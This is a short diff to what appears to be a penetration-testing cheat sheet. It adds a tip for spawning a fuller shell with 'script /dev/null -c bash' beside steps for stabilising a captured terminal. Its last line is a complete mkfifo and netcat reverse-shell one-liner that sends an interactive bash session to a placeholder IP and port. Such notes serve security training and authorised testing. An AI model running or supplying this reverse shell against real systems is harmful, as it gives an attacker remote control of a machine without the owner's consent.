@@ -317,6 +317,9 @@ CTRL + z
 
 $ stty raw -echo; fg
 $ export TERM=xterm
+
+if there is no shell, you can try:
+$ script /dev/null -c bash
 ```
 ```
 $ rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc <IP> <PORT> >/tmp/f
